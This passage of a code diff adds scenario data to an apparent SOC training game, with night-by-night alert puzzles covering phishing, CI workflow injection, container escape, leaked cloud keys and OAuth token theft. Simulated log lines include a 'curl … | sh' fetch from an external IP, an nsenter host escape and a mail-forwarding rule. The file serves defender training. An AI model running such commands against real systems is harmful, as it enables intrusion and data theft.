+  'user:a.moreau':['Adele Moreau · Executive assistant to the CFO · data room owner',60],
+  'user:k.lee':['Karen Lee · Legal ops',40],
+  'key:anon-links':['12 "Anyone with the link" shares on /sites/ProjectAnchor · created tonight',0],
+  'domain:whitlockllp.com':['Outside counsel (approved)',80],
+  'domain:anchor-docs-review.com':['Domain registered 4 days ago',0],
+  'ip:37.120.233.226':['External · VPS · no history',0]
+ },
+ alias:{},
+ bg:[
+  [0.5,'ITSM',R`LGL-31: k.lee scheduled share of Anchor closing binder to whitlockllp.com (specific people, 14-day expiry) at 00:30.`],
+  [1,'Policy',R`Project Anchor: anonymous sharing is prohibited. Specific-people links only.`],
+  [8,'Email',R`inbound to=a.moreau from="Whitlock LLP e-sign" <sign@anchor-docs-review.com> subject="Signature required: Anchor closing statement" link=https://anchor-docs-review.com/s/8f2`]
+ ],
+ noise:[
+  {id:'n25a',t:92,sev:'Medium',src:'Cloud',title:'External sharing from the deal data room',
+   desc:'Files from Project Anchor were shared outside the company.',
+   ev:[[92,'SharePoint',R`share by=k.lee folder=/sites/ProjectAnchor/Closing type=specific-people to=*@whitlockllp.com expiry=14d ref=LGL-31`,1]],
+   hint:'Specific people, expiry, approved counsel, ticket?',explain:'False positive. The scheduled, policy-compliant share to outside counsel.'},
+  {id:'n25b',t:30,sev:'Medium',src:'Identity',title:'Executive assistant signed in at night',
+   desc:'The CFO\u2019s assistant signed in after 23:00.',
+   ev:[[30,'Entra ID',R`signin user=a.moreau result=success ip=home ISP (usual) device=compliant mfa=push`,1]],
+   hint:'Usual IP and device?',explain:'False positive as an alert. It\u2019s her, from home. What happens next is the question.'},
+  {id:'n25c',t:150,sev:'Medium',src:'Email',title:'Large email with attachments to an external law firm',
+   desc:'40 MB sent outside.',
+   ev:[[150,'Email',R`outbound from=k.lee to=deal-team@whitlockllp.com attachments=Anchor_disclosures.zip size=40MB tls=enforced`,1]],
+   hint:'Approved counsel?',explain:'False positive. Legal ops to approved counsel over enforced TLS.'},
+  {id:'n25d',t:220,sev:'Low',src:'Cloud',title:'Sensitivity label downgraded',
+   desc:'A document label was changed from Highly Confidential to Confidential.',
+   ev:[[220,'Purview',R`label change file="Anchor_press_release_FINAL.docx" Highly Confidential→Confidential by=k.lee justification="approved for release 08:00"`,1]],
+   hint:'What file?',explain:'False positive. The press release, approved for the morning.'}
+ ],
+ chains:[
+  {name:'Main incident: assistant phished → anonymous links → leak', main:true, delay:{ent:'domain:anchor-docs-review.com',mins:30},
+   steps:[
+    {id:'n25c1',t:16,stage:'Initial access (AiTM)',sev:'Medium',src:'Identity',title:'Executive assistant session replayed from a VPS',
+     desc:'A second session for a.moreau appeared from hosting infrastructure right after she clicked an e-sign link.',
+     req:[],adds:['user:a.moreau','ip:37.120.233.226','domain:anchor-docs-review.com'],
+     ev:[[-0.5,'Proxy',R`user=a.moreau GET https://anchor-docs-review.com/s/8f2 category=Newly registered`,1],[0,'Entra ID',R`signin user=a.moreau result=success mfa=satisfied ip=37.120.233.226 ua="python-httpx"`,1]],
+     hint:'Who is anchor-docs-review.com?',explain:'Real attack. AiTM phishing dressed as the law firm. Disable a.moreau and block the domain.'},
+    {id:'n25c2',t:50,stage:'Exposure',sev:'High',src:'Cloud',title:'12 anonymous links created on the deal data room',
+     desc:'"Anyone with the link" shares were created on the most sensitive folders.',
+     req:['user:a.moreau'],adds:['key:anon-links'],
+     ev:[[0,'SharePoint',R`share by=a.moreau folders=/sites/ProjectAnchor/{Financials,Keel,BoardDecks} type=anyone links=12 expiry=none key=anon-links ip=37.120.233.226`,1]],
+     hint:'Read the policy.',explain:'Real attack. Prohibited anonymous links. Revoke anon-links.'},
+    {id:'n25c3',t:100,stage:'Exfiltration',sev:'High',src:'Cloud',title:'Anonymous links opened from three countries',
+     desc:'The new links are being used by unauthenticated visitors.',
+     req:['key:anon-links'],adds:[],
+     ev:[[0,'SharePoint',R`anonymous access links=anon-links downloads=1,140 files src=3 countries (VPN exits)`,1]],
+     hint:'Revoke the links.',explain:'Real attack. The deal room is being downloaded.'},
+    {id:'n25c4',t:150,stage:'Persistence',sev:'High',src:'Email',title:'Inbox rule forwards deal email outside',
+     desc:'A rule on the assistant\u2019s mailbox forwards anything mentioning "Anchor" or "Keel".',
+     req:['user:a.moreau'],adds:[],
+     ev:[[0,'M365',R`New-InboxRule user=a.moreau name="." forwardTo=adele.m.private@protonmail-box.net conditions=subject contains "Anchor","Keel" ip=37.120.233.226`,1]],
+     hint:'Rules named "."',explain:'Real attack. Ongoing deal intelligence.'},
+    {id:'n25c5',t:220,stage:'Extortion',sev:'Critical',src:'Email',title:'Extortion email: "Keel" deal terms with a 24-hour deadline',fatal:true,
+     desc:'The board received a demand with screenshots of the Keel valuation.',
+     req:['key:anon-links'],adds:[],
+     ev:[[0,'Email',R`inbound to=board@harborline.com subject="Keel. 24 hours." attachments=keel_valuation.png`,1]],
+     hint:'',explain:'The data room is out.',
+     lose:'Twelve anonymous links on the deal room were all it took. The next acquisition\u2019s valuation is in an extortion email, and regulators will want to know who knew what, and when.'}
+   ]}
+ ]
+},
+/* =============================== MONTH 2 · WEEK 6 · CLOUD NATIVE =============================== */
+/* --------------------------------- NIGHT 26 --------------------------------- */
+{
+ id:'n26', num:26, week:6, name:'Pipeline',
+ tag:'A stranger opened a pull request. The workflow ran it with production secrets.',
+ based:'CI/CD workflow injection, where a privileged pull_request_target workflow runs untrusted fork code with secrets, a pattern behind several 2024–2025 open-source supply-chain incidents, here leading to a payment-page web skimmer.',
+ brief:'Harborline open-sourced its carrier SDK this fall. The repo’s CI runs on a self-hosted runner inside the production network. Week 6 is all cloud: pipelines, containers, keys, SaaS.',
+ intel:[
+  'pull_request_target workflows run with repository secrets. If they check out the fork’s code, the fork controls the runner.',
+  'RUNNER-07 is a self-hosted runner with network access to production.',
+  'Tonight: release 5.3 is pushed by the release pipeline at 02:00 (CHG-3101), and PROD_DEPLOY_KEY is rotated weekly on Wednesdays.'
+ ],
+ ents:{
+  'host:RUNNER-07':['Self-hosted CI runner · production network · 10.40.8.17',120],
+  'user:ext-contrib':['GitHub account "ext-contrib" · created 9 days ago · first contribution today',0],
+  'user:m.price':['Mira Price · Platform engineer, SDK maintainer',40],
+  'user:renovate-bot':['Dependency update bot (approved)',30],
+  'key:prod-deploy-secret':['Repository secret PROD_DEPLOY_KEY · assumes the cloud deploy role',150],
+  'host:portal-web':['Kubernetes deployment · customer portal (checkout pages)',300],
+  'ip:141.105.71.33':['External · VPS · no history',0],
+  'domain:cdn-jsdelivery.net':['Domain registered 11 days ago',0]
+ },
+ alias:{'10.40.8.17':'host:RUNNER-07'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3101: release pipeline pushes portal 5.3 to production at 02:00.`],
+  [1,'Policy',R`CI: workflows triggered by forks must not access secrets. Exception: label-pr.yml (legacy, pending review SEC-430).`],
+  [2,'GitHub',R`repo harborline/carrier-sdk: PR #2290 from m.price merged (docs)`]
+ ],
+ noise:[
+  {id:'n26a',t:24,sev:'Medium',src:'CI',title:'Workflow run triggered from a fork',
+   desc:'A pull request from a fork started a CI workflow.',
+   ev:[[24,'CI',R`workflow=tests.yml trigger=pull_request (no secrets) pr=#2288 author=renovate-bot run_on=github-hosted`,1]],
+   hint:'Which trigger, which runner, any secrets?',explain:'False positive. The safe pull_request trigger, on a GitHub-hosted runner, with no secrets.'},
+  {id:'n26b',t:130,sev:'Medium',src:'Cloud',title:'Container image pushed to production registry at night',
+   desc:'A new portal image was pushed.',
+   ev:[[130,'Registry',R`push image=portal-web:5.3.0 by=release-pipeline signed=cosign(valid) ref=CHG-3101`,1]],
+   hint:'Signed, and by whom?',explain:'False positive. The scheduled, signed release. Compare it with the unsigned image later.'},
+  {id:'n26c',t:64,sev:'Low',src:'CI',title:'Dependency update PR opened',
+   desc:'A bot opened a PR updating 4 packages.',
+   ev:[[64,'GitHub',R`pr=#2292 author=renovate-bot title="chore(deps): update axios to 1.7.9" checks=passed`,1]],
+   hint:'Approved bot?',explain:'False positive. The approved dependency bot.'},
+  {id:'n26d',t:214,sev:'Medium',src:'Cloud',title:'Secret value changed',
+   desc:'A repository secret was updated.',
+   ev:[[214,'GitHub',R`secret update name=STAGING_DB_URL by=m.price note="weekly rotation (staging)"`,1]],
+   hint:'Which secret?',explain:'False positive. A routine staging rotation by the maintainer.'}
+ ],
+ chains:[
+  {name:'Main intrusion: workflow injection → deploy key → web skimmer', main:true, delay:{ent:'ip:141.105.71.33',mins:30},
+   steps:[
+    {id:'n26c1',t:14,stage:'Initial access (workflow injection)',sev:'Medium',src:'CI',title:'Fork PR triggered a privileged workflow on the production runner',
+     desc:'pull_request_target checked out the fork’s code on RUNNER-07.',
+     req:[],adds:['host:RUNNER-07','user:ext-contrib'],
+     ev:[[0,'CI',R`workflow=label-pr.yml trigger=pull_request_target pr=#2291 author=ext-contrib checkout=fork head (untrusted) run_on=RUNNER-07 secrets=available`,1]],
+     hint:'Compare it with the renovate-bot run.',explain:'Real attack. Untrusted code on a privileged runner. Isolate RUNNER-07 and disable ext-contrib.'},
+    {id:'n26c2',t:44,stage:'Secret theft',sev:'High',src:'CI',title:'Build step exfiltrated a double-encoded secret',
+     desc:'The PR’s test script printed an encoded blob and called out to a VPS.',
+     req:['host:RUNNER-07'],adds:['key:prod-deploy-secret','ip:141.105.71.33'],
+     ev:[[0,'CI',R`step="npm test" output=base64 blob len=2,400 (PROD_DEPLOY_KEY double-encoded, masking bypassed) key=prod-deploy-secret`,1],[0.4,'Sysmon 3',R`host=RUNNER-07 image=node dst=141.105.71.33:443 bytes_out=3KB`,1]],
+     hint:'Masking only hides exact matches.',explain:'Real attack. Revoke prod-deploy-secret and block the IP.'},
+    {id:'n26c3',t:92,stage:'Cloud access',sev:'High',src:'Cloud',title:'Deploy role assumed from outside CI',
+     desc:'The deploy role was used from a VPS.',
+     req:['key:prod-deploy-secret'],adds:[],
+     ev:[[0,'CloudTrail',R`AssumeRole role=prod-deploy key=prod-deploy-secret src=141.105.71.33 ua=aws-cli`,1]],
+     hint:'Revoking the secret matters more than isolating the runner now.',explain:'Real attack. Stolen deploy rights in use.'},
+    {id:'n26c4',t:140,stage:'Tampering',sev:'Critical',src:'Cloud',title:'Unsigned image deployed to the customer portal',
+     desc:'The portal deployment was patched to an unsigned image.',
+     req:['key:prod-deploy-secret'],adds:['host:portal-web'],
+     ev:[[0,'K8s audit',R`patch deployment=portal-web image=portal-web:5.3.0-hotfix signed=no actor=prod-deploy src=141.105.71.33`,1]],
+     hint:'Compare it with the 02:00 release.',explain:'Real attack. Isolate portal-web (roll back) and revoke the key.'},
+    {id:'n26c5',t:190,stage:'Skimmer live',sev:'Critical',src:'Web',title:'Checkout page loading script from a new domain',
+     desc:'A script from a lookalike CDN now loads on every checkout page.',
+     req:['host:portal-web'],adds:['domain:cdn-jsdelivery.net'],
+     ev:[[0,'CSP report',R`page=/checkout script-src=https://cdn-jsdelivery.net/v2/analytics.js blocked=no (report-only)`,1]],
+     hint:'Last chance.',explain:'Real attack. A card skimmer. Block the domain and roll back.'},
+    {id:'n26c6',t:244,stage:'Theft',sev:'Critical',src:'Web',title:'Payment cards exfiltrated from checkout',fatal:true,
+     desc:'Card data is being posted to the skimmer domain.',
+     req:['host:portal-web'],adds:[],
+     ev:[[0,'Proxy',R`POST https://cdn-jsdelivery.net/collect count=1,900 (card form data)`,1]],
+     hint:'',explain:'Customers paid, and so did the attacker.',
+     lose:'A stranger’s pull request ran with production secrets, swapped the checkout image and skimmed 1,900 payment cards before sunrise.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 27 --------------------------------- */
+{
+ id:'n27', num:27, week:6, name:'Container Escape',
+ tag:'Port 10250 on one worker node was open to the internet for a day. That was enough.',
+ based:'Exposed kubelet APIs and privileged pods that allow container escape to the node and its cloud role, Kubernetes misconfigurations exploited by both cryptominers and data thieves.',
+ brief:'A security-group change yesterday accidentally exposed one Kubernetes worker’s kubelet to the internet. Your cluster also runs a privileged monitoring pod with host access.',
+ intel:[
+  'The kubelet API (10250) allows exec into pods if anonymous auth is on. It is on k8s-node-07 (CFG-88).',
+  'metrics-exporter runs privileged with hostPID. Known risk, accepted in 2024.',
+  'Tonight: t.engel is on call. A new EDR DaemonSet rolls out (CHG-3110).'
+ ],
+ ents:{
+  'host:k8s-node-07':['Kubernetes worker node · prod cluster · 10.40.20.7',200],
+  'host:metrics-exporter':['Kubernetes pod · monitoring/metrics-exporter · privileged, hostPID',80],
+  'host:k8s-node-03':['Kubernetes worker node · prod cluster · 10.40.20.3',200],
+  'key:node-role':['Cloud instance role on worker nodes (EKS node role)',150],
+  'user:t.engel':['Theo Engel · SRE, on call',60],
+  'ip:91.191.209.18':['External · VPS · no history',0]
+ },
+ alias:{'10.40.20.7':'host:k8s-node-07','10.40.20.3':'host:k8s-node-03'},
+ bg:[
+  [0.5,'Audit',R`CFG-88: kubelet anonymous-auth=true on k8s-node-07 (fix scheduled Friday).`],
+  [1,'ITSM',R`CHG-3110: EDR DaemonSet (privileged) rolling out to prod cluster tonight.`],
+  [1.5,'ITSM',R`NET-512: security group sg-workers edited yesterday 16:40 (ingress change, owner a.morgan).`],
+  [2,'PagerDuty',R`On call: t.engel (SRE).`]
+ ],
+ noise:[
+  {id:'n27a',t:28,sev:'Medium',src:'Kubernetes',title:'kubectl exec into a production pod',
+   desc:'An interactive shell was opened in a production pod.',
+   ev:[[28,'K8s audit',R`verb=create resource=pods/exec ns=payments pod=payments-api user=t.engel src=10.40.0.5 (VPN) ref=INC-6101`,1]],
+   hint:'On call? Incident?',explain:'False positive. The on-call SRE working an incident.'},
+  {id:'n27b',t:74,sev:'High',src:'Kubernetes',title:'Privileged DaemonSet created',
+   desc:'A DaemonSet with privileged: true and hostPID was deployed.',
+   ev:[[74,'K8s audit',R`create daemonset=edr-sensor ns=security privileged=true hostPID=true by=platform-pipeline ref=CHG-3110`,1]],
+   hint:'Ticket?',explain:'False positive. The EDR sensor. It needs host access, by design.'},
+  {id:'n27c',t:120,sev:'Medium',src:'Cloud',title:'Security group rule modified',
+   desc:'An inbound rule changed on the worker security group.',
+   ev:[[120,'CloudTrail',R`RevokeSecurityGroupIngress group=sg-workers port=10250 cidr=0.0.0.0/0 by=a.morgan ref=NET-512-fix`,1]],
+   hint:'Is the rule being added or removed?',explain:'False positive, and good news: the accidental exposure is being closed. (Was it in time?)'},
+  {id:'n27d',t:206,sev:'Low',src:'Kubernetes',title:'Node scaled out',
+   desc:'A new node joined the cluster.',
+   ev:[[206,'K8s audit',R`node join name=k8s-node-11 by=cluster-autoscaler reason=pending pods`,1]],
+   hint:'Autoscaler?',explain:'False positive. Normal autoscaling.'}
+ ],
+ chains:[
+  {name:'Main intrusion: exposed kubelet → privileged pod → cloud role', main:true, delay:{ent:'ip:91.191.209.18',mins:30},
+   steps:[
+    {id:'n27c1',t:16,stage:'Initial access (exposed kubelet)',sev:'Medium',src:'Kubernetes',title:'Anonymous request to the kubelet exec endpoint from the internet',
+     desc:'An unauthenticated client called /exec on a worker node’s kubelet.',
+     req:[],adds:['host:k8s-node-07','ip:91.191.209.18'],
+     ev:[[0,'kubelet',R`host=k8s-node-07 POST /exec/monitoring/metrics-exporter/exporter?command=sh user=system:anonymous src=91.191.209.18 status=101`,1]],
+     hint:'Read CFG-88 and NET-512.',explain:'Real attack. Isolate (cordon and drain) k8s-node-07 and block the IP.'},
+    {id:'n27c2',t:48,stage:'Execution',sev:'High',src:'Kubernetes',title:'Shell spawned in the privileged monitoring pod',
+     desc:'An interactive shell in metrics-exporter downloaded a tool.',
+     req:['host:k8s-node-07'],adds:['host:metrics-exporter'],
+     ev:[[0,'Falco',R`pod=metrics-exporter ns=monitoring shell=sh cmd="curl -s http://91.191.209.18/k | sh" node=k8s-node-07`,1]],
+     hint:'This pod is privileged.',explain:'Real attack. Isolate the pod.'},
+    {id:'n27c3',t:96,stage:'Container escape',sev:'Critical',src:'Kubernetes',title:'nsenter into the host namespaces',
+     desc:'The pod broke out onto the worker node.',
+     req:['host:metrics-exporter'],adds:[],
+     ev:[[0,'Falco',R`pod=metrics-exporter cmd="nsenter -t 1 -m -u -i -n sh" result=host shell node=k8s-node-07`,1]],
+     hint:'hostPID makes this trivial.',explain:'Real attack. Root on the node.'},
+    {id:'n27c4',t:144,stage:'Cloud credential theft',sev:'High',src:'Cloud',title:'Node role credentials used from outside the cloud',
+     desc:'The worker node’s instance role was used from a VPS.',
+     req:['host:k8s-node-07'],adds:['key:node-role'],
+     ev:[[0,'GuardDuty',R`InstanceCredentialExfiltration.OutsideAWS role=node-role src=91.191.209.18`,1]],
+     hint:'Revoke the role sessions.',explain:'Real attack. Revoke node-role sessions.'},
+    {id:'n27c5',t:192,stage:'Secrets theft',sev:'Critical',src:'Cloud',title:'Every secret in Secrets Manager read',
+     desc:'The node role (over-privileged) read all production secrets.',
+     req:['key:node-role'],adds:[],
+     ev:[[0,'CloudTrail',R`GetSecretValue count=148 role=node-role src=91.191.209.18`,1]],
+     hint:'Last chance.',explain:'Real attack. Database credentials included.'},
+    {id:'n27c6',t:240,stage:'Exfiltration',sev:'Critical',src:'Cloud',title:'Production database snapshot shared to an external account',fatal:true,
+     desc:'A snapshot of the customer DB is now visible to another cloud account.',
+     req:['key:node-role'],adds:[],
+     ev:[[0,'CloudTrail',R`ModifyDBSnapshotAttribute snapshot=prod-customers-1209 add=account 7731… role=node-role`,1]],
+     hint:'',explain:'The customer database left in one API call.',
+     lose:'One exposed port, one privileged pod and one over-privileged node role. The customer database snapshot now belongs to someone else.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 28 --------------------------------- */
+{
+ id:'n28', num:28, week:6, name:'Token Spill',
+ tag:'A developer pushed a scratch repo at 23:09. The bots found the key at 23:11.',
+ based:'Cloud keys leaked in public code repositories, typically found and abused by automated bots within minutes for cryptomining and data theft.',
+ brief:'Tonight is fast. A developer pushed a "scratch" project to his personal public GitHub with a real cloud key in it. You have minutes, not hours.',
+ intel:[
+  'Leaked cloud keys on public repos are typically abused within 2–5 minutes.',
+  'Docs repos contain example keys like AKIAIOSFODNN7EXAMPLE. They’re not real.',
+  'Tonight: the access key for build-bot is rotated at 02:00 (CHG-3120).'
+ ],
+ ents:{
+  'key:AKIAHBPUBLEAK':['Access key for IAM user build-bot · active · used by nightly builds',100],
+  'key:AKIAHBPERSIST':['Access key for IAM user "support-sync" · created tonight',0],
+  'user:d.holm':['Devin Holm · Backend developer',40],
+  'host:DEV-LT-31':['Developer laptop · d.holm · 10.40.1.31',60],
+  'ip:45.155.204.77':['External · VPS · no history',0],
+  'ip:185.244.25.16':['External · VPS · no history',0]
+ },
+ alias:{'10.40.1.31':'host:DEV-LT-31'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3120: rotate build-bot access key 02:00 (automated).`],
+  [1,'GitHub',R`secret scanning enabled for public repos of org members (alerts to SOC).`],
+  [8,'Proxy',R`host=DEV-LT-31 user=d.holm git push https://github.com/d-holm/scratch (public)`]
+ ],
+ noise:[
+  {id:'n28a',t:30,sev:'Low',src:'GitHub',title:'Secret scanning: AWS key in documentation',
+   desc:'A key-shaped string was found in a public docs repo.',
+   ev:[[30,'GitHub',R`secret-scanning repo=harborline/carrier-sdk-docs file=quickstart.md match=AKIAIOSFODNN7EXAMPLE status=not active (well-known example)`,1]],
+   hint:'Read the intel note.',explain:'False positive. The official example key from cloud docs. It has never worked.'},
+  {id:'n28b',t:120,sev:'Medium',src:'Cloud',title:'Access key rotated',
+   desc:'An access key was deactivated and a new one created.',
+   ev:[[120,'CloudTrail',R`UpdateAccessKey user=build-bot status=Inactive + CreateAccessKey by=rotation-lambda ref=CHG-3120`,1]],
+   hint:'Ticket? (Too late, though?)',explain:'False positive. The scheduled rotation, two hours too late to help tonight.'},
+  {id:'n28c',t:70,sev:'Medium',src:'Cloud',title:'Spike in EC2 instance launches',
+   desc:'Many instances launched in a short window.',
+   ev:[[70,'CloudTrail',R`RunInstances count=24 region=us-east-1 by=autoscaling group=portal-asg reason=scheduled scale-up`,1]],
+   hint:'Which region and who launched them?',explain:'False positive. Scheduled autoscaling in the home region.'},
+  {id:'n28d',t:210,sev:'Low',src:'GitHub',title:'New public repository by an org member',
+   desc:'A member created a public repository.',
+   ev:[[210,'GitHub',R`repo create name=m-price/k8s-notes visibility=public by=m.price secret-scan=clean`,1]],
+   hint:'Clean scan?',explain:'False positive. A clean notes repo.'}
+ ],
+ chains:[
+  {name:'Main incident: leaked key → bots → data', main:true,
+   steps:[
+    {id:'n28c1',t:10,stage:'Exposure (public repo)',sev:'Low',src:'GitHub',title:'Secret scanning: live AWS key pushed to a public repository',
+     desc:'A real, active key was found in a personal public repo.',
+     req:[],adds:['key:AKIAHBPUBLEAK'],
+     ev:[[0,'GitHub',R`secret-scanning repo=d-holm/scratch file=deploy.sh match=AKIAHBPUBLEAK status=ACTIVE pushed=23:09 by=d.holm`,1]],
+     hint:'Compare it with the docs alert. Active or not?',explain:'Real incident. An active key in public. Revoke AKIAHBPUBLEAK now, because bots will find it in minutes.'},
+    {id:'n28c2',t:22,stage:'Bot abuse',sev:'High',src:'Cloud',title:'Leaked key used from three countries within 12 minutes',
+     desc:'GetCallerIdentity calls from several VPSes.',
+     req:['key:AKIAHBPUBLEAK'],adds:['ip:45.155.204.77','ip:185.244.25.16'],
+     ev:[[0,'CloudTrail',R`GetCallerIdentity key=AKIAHBPUBLEAK src=45.155.204.77, 185.244.25.16, +1 ua=boto3`,1]],
+     hint:'This is what "minutes" looks like.',explain:'Real attack. Revoke the key.'},
+    {id:'n28c3',t:66,stage:'Persistence',sev:'High',src:'Cloud',title:'New IAM user with its own access key',
+     desc:'The bot created a backdoor user.',
+     req:['key:AKIAHBPUBLEAK'],adds:['key:AKIAHBPERSIST'],
+     ev:[[0,'CloudTrail',R`CreateUser user=support-sync + CreateAccessKey key=AKIAHBPERSIST + AttachUserPolicy AdministratorAccess src=45.155.204.77`,1]],
+     hint:'Now there are two keys.',explain:'Real attack. Revoke AKIAHBPERSIST too.'},
+    {id:'n28c4',t:126,stage:'Resource hijacking',sev:'High',src:'Cloud',title:'64 GPU instances across 4 unused regions',
+     desc:'Cryptomining fleet.',
+     req:[['key:AKIAHBPUBLEAK','key:AKIAHBPERSIST']],adds:[],
+     ev:[[0,'CloudTrail',R`RunInstances type=g5.12xlarge count=64 regions=ap-south-1,sa-east-1,eu-north-1,me-central-1`,1]],
+     hint:'Compare it with the autoscaling event.',explain:'Real attack. About $1,800 an hour.'},
+    {id:'n28c5',t:186,stage:'Collection',sev:'Critical',src:'Cloud',title:'Every S3 bucket listed and the largest copied',
+     desc:'The backdoor user is syncing buckets out.',
+     req:[['key:AKIAHBPUBLEAK','key:AKIAHBPERSIST']],adds:[],
+     ev:[[0,'CloudTrail',R`s3 sync bucket=hl-shipments-archive dst=external objects=3.1M key=AKIAHBPERSIST`,1]],
+     hint:'Last chance.',explain:'Real attack. Data theft on top of mining.'},
+    {id:'n28c6',t:246,stage:'Impact',sev:'Critical',src:'Intel',title:'Shipment archive posted for sale',fatal:true,
+     desc:'Your archive is on a criminal forum.',
+     req:[['key:AKIAHBPUBLEAK','key:AKIAHBPERSIST']],adds:[],
+     ev:[[0,'Intel',R`forum listing "Harborline shipments archive 3.1M records"`,1]],
+     hint:'',explain:'A scratch repo became a breach.',
+     lose:'Two minutes after a git push, bots had the key. By morning there’s a mining fleet in four regions, a backdoor admin user, and the shipment archive is for sale.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 29 --------------------------------- */
+{
+ id:'n29', num:29, week:6, name:'Connected App',
+ tag:'The chat widget vendor got breached. Its token into your CRM still works.',
+ based:'The 2025 wave of SaaS data theft through compromised third-party connected apps, where stolen OAuth tokens were used to bulk-export CRM data and then mine it for secrets.',
+ brief:'Harborline’s CRM has a dozen connected apps: chat widgets, marketing tools, e-signature. Each holds an OAuth token with API access. Tonight one of those vendors is the way in.',
+ intel:[
+  'ChatAssist (customer chat widget) calls the CRM API from its published IP range 52.4.120.0/24.',
+  'Support cases sometimes contain pasted credentials. A 2024 audit found 31.',
+  'Tonight: the data team’s scheduled Bulk API export runs at 01:00 (DATA-402), and a new e-sign app is authorized (CHG-3130).'
+ ],
+ ents:{
+  'vendor:ChatAssist':['Third-party chat app connected to Harborline CRM · OAuth, full API',150],
+  'key:crm-oauth-token':['OAuth refresh token · ChatAssist → Harborline CRM',0],
+  'key:AKIAHBSUPPORT':['Access key pasted into a 2024 support case (IAM user legacy-integration)',60],
+  'user:l.okafor':['Lina Okafor · CRM administrator',60],
+  'user:svc_dataexport':['Service account · scheduled CRM exports for the data team',80],
+  'ip:208.68.36.95':['External · VPS · no history',0]
+ },
+ alias:{},
+ bg:[
+  [0.5,'ITSM',R`DATA-402: scheduled Bulk API export of Opportunities by svc_dataexport at 01:00.`],
+  [1,'ITSM',R`CHG-3130: authorize SignFast e-signature connected app (admin approved by l.okafor).`],
+  [1.5,'Intel',R`ChatAssist published API egress range: 52.4.120.0/24.`]
+ ],
+ noise:[
+  {id:'n29a',t:26,sev:'Medium',src:'CRM',title:'New connected app authorized',
+   desc:'An OAuth app was granted CRM access.',
+   ev:[[26,'CRM',R`connected app authorize app=SignFast scopes=api,refresh_token by=l.okafor ref=CHG-3130`,1]],
+   hint:'Ticket?',explain:'False positive. The approved e-sign app.'},
+  {id:'n29b',t:122,sev:'Medium',src:'CRM',title:'Bulk API export job',
+   desc:'A bulk export of a large object.',
+   ev:[[122,'CRM',R`bulk job object=Opportunity rows=410,000 user=svc_dataexport src=10.40.2.14 ref=DATA-402`,1]],
+   hint:'Who, from where, ticket?',explain:'False positive. The data team’s scheduled export from inside the network.'},
+  {id:'n29c',t:76,sev:'Low',src:'CRM',title:'API usage spike',
+   desc:'API calls doubled for an hour.',
+   ev:[[76,'CRM',R`api calls=2.1x baseline client=MarketingSync cause="month-end campaign sync" src=published range`,1]],
+   hint:'Known client, known range?',explain:'False positive. Month-end marketing sync.'},
+  {id:'n29d',t:200,sev:'Medium',src:'CRM',title:'Admin logged in as another user',
+   desc:'An admin used "Login As" on a customer-support user.',
+   ev:[[200,'CRM',R`login-as admin=l.okafor target=support.agent7 ticket=SUP-8812 reason="reproduce case layout bug"`,1]],
+   hint:'Ticket and reason?',explain:'False positive. Ticketed troubleshooting.'}
+ ],
+ chains:[
+  {name:'Main intrusion: vendor token → CRM export → secrets → cloud', main:true, delay:{ent:'ip:208.68.36.95',mins:30},
+   steps:[
+    {id:'n29c1',t:18,stage:'Initial access (stolen OAuth token)',sev:'Medium',src:'CRM',title:'Connected app querying the CRM from outside its published range',
+     desc:'ChatAssist’s token is being used from an unknown VPS.',
+     req:[],adds:['vendor:ChatAssist','key:crm-oauth-token','ip:208.68.36.95'],
+     ev:[[0,'CRM',R`api client=ChatAssist token=crm-oauth-token src=208.68.36.95 (not in 52.4.120.0/24) query="SELECT Id,Name,Email FROM Contact LIMIT 2000"`,1]],
+     hint:'Read the intel on ChatAssist’s range.',explain:'Real attack. The vendor was breached upstream. Revoke the token (or suspend ChatAssist) and block the IP.'},
+    {id:'n29c2',t:64,stage:'Collection',sev:'High',src:'CRM',title:'Bulk export of every support case with attachments',
+     desc:'All Cases exported through the connected app’s token.',
+     req:['key:crm-oauth-token'],adds:[],
+     ev:[[0,'CRM',R`bulk job object=Case rows=212,000 attachments=yes client=ChatAssist src=208.68.36.95`,1]],
+     hint:'Compare it with DATA-402.',explain:'Real attack. Every support conversation ever.'},
+    {id:'n29c3',t:116,stage:'Secret mining',sev:'High',src:'CRM',title:'Search of case text for keys and passwords',
+     desc:'Queries hunting for credential patterns in support cases.',
+     req:['key:crm-oauth-token'],adds:[],
+     ev:[[0,'CRM',R`query="SELECT Description FROM Case WHERE Description LIKE '%AKIA%' OR LIKE '%password%'" hits=31 client=ChatAssist`,1]],
+     hint:'Read the audit note.',explain:'Real attack. They’re mining your support data for credentials.'},
+    {id:'n29c4',t:166,stage:'Cloud access',sev:'Critical',src:'Cloud',title:'Key from a 2024 support case used against cloud',
+     desc:'An access key pasted into a case is now being used.',
+     req:['key:crm-oauth-token'],adds:['key:AKIAHBSUPPORT'],
+     ev:[[0,'CloudTrail',R`GetCallerIdentity key=AKIAHBSUPPORT src=208.68.36.95 user=legacy-integration`,1]],
+     hint:'Revoke it.',explain:'Real attack. Revoke AKIAHBSUPPORT.'},
+    {id:'n29c5',t:226,stage:'Data theft (cloud)',sev:'Critical',src:'Cloud',title:'Production data read with the support-case key',fatal:true,
+     desc:'legacy-integration had read access to the shipment data lake.',
+     req:['key:AKIAHBSUPPORT'],adds:[],
+     ev:[[0,'CloudTrail',R`s3 GetObject bucket=hl-datalake objects=1.2M key=AKIAHBSUPPORT`,1]],
+     hint:'',explain:'From chat widget to data lake.',
+     lose:'A breached chat vendor’s token exported every support case, found a key someone pasted in 2024, and walked into the data lake.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 30 --------------------------------- */
+{
+ id:'n30', num:30, week:6, name:'PassRole',
+ tag:'The intern can’t do much. But the intern can create a function that can.',
+ based:'Cloud privilege escalation through iam:PassRole and serverless functions, followed by tampering with logging, a common path in cloud incident reports.',
+ brief:'A data intern’s access key lives on his laptop. His role can create serverless functions and pass a role to them. Somebody read the IAM docs more carefully than whoever wrote the policy.',
+ intel:[
+  'iam:PassRole plus lambda:CreateFunction means you can run code as any role you’re allowed to pass.',
+  'Tonight: CI deploys billing-sync v12 (CHG-3140), and a new organization CloudTrail trail is added (CHG-3142).',
+  'Interns: w.ito (data) and a.kemp (data) both run Athena queries late.'
+ ],
+ ents:{
+  'key:AKIAHBITO':['Access key for w.ito · data intern · can create Lambda functions and pass "ops-admin"',40],
